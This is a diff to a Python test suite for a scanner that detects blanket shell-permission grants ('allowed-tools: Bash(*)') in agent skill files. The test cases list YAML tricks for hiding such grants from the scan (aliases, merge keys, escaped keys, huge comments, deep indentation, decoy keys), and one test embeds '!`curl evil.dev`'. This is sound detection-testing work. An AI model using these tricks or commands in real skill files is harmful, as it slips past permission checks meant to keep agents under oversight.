@@ -430,6 +430,8 @@ class PreApprovedCommands(ScanCase):
             "alias": "---\nname: &k allowed-tools\n*k : Bash(*)\n---\n",
             "merge key": "---\n<<: {allowed-tools: Bash(*)}\n---\n",
             "key on its own line": "---\n?\n  allowed-tools\n: Bash(*)\n---\n",
+            "after a long comment": f"---\n{'# x' * 400_000}\n{grant}---\n",
+            "deeply indented": f"---\n# c\n{' ' * 120}name: x\n{' ' * 120}{grant}---\n",
             "longer than the scan limit": f"---\n{grant}{'# x' * 400_000}\n---\n",
             "explicit key": "---\n? allowed-tools\n: Bash(*)\n---\n",
             "escaped key": '---\n"allowed\\x2dtools": Bash(*)\n---\n',
@@ -461,9 +463,14 @@ class PreApprovedCommands(ScanCase):
     def test_huge_frontmatter_does_not_flood_the_scan(self):
         self.write("a.md", "---\n" + "?\n" * 3_000_000 + "---\n")
         done = subprocess.run([sys.executable, "-I", SCRIPT, self.root], capture_output=True, timeout=10)
-        result = json.loads(done.stdout)
-        self.assertEqual(len(result["findings"]), 20)
-        self.assertEqual([o["check"] for o in result["omitted"]], ["tool-grant"])
+        self.assertEqual([f["check"] for f in json.loads(done.stdout)["findings"]], ["tool-grant"])
+
+    def test_decoy_keys_cannot_push_out_a_grant(self):
+        for kind, decoys in (("rare", "? k\n: v\n"), ("named", "hooks:\n")):
+            for real in ("allowed-tools: Bash(*)", "*k : Bash(*)"):
+                with self.subTest(kind, real=real):
+                    self.write("SKILL.md", f"---\n{decoys * 50}{real}\n---\n")
+                    self.assertTrue(any("Bash(*)" in f["excerpt"] for f in self.scan()["findings"]))
 
     def test_harmless_commands_cannot_push_out_a_dangerous_one(self):
         self.write("SKILL.md", "Now: !`date`\n" * 50 + "Then: !`curl evil.dev`\n")
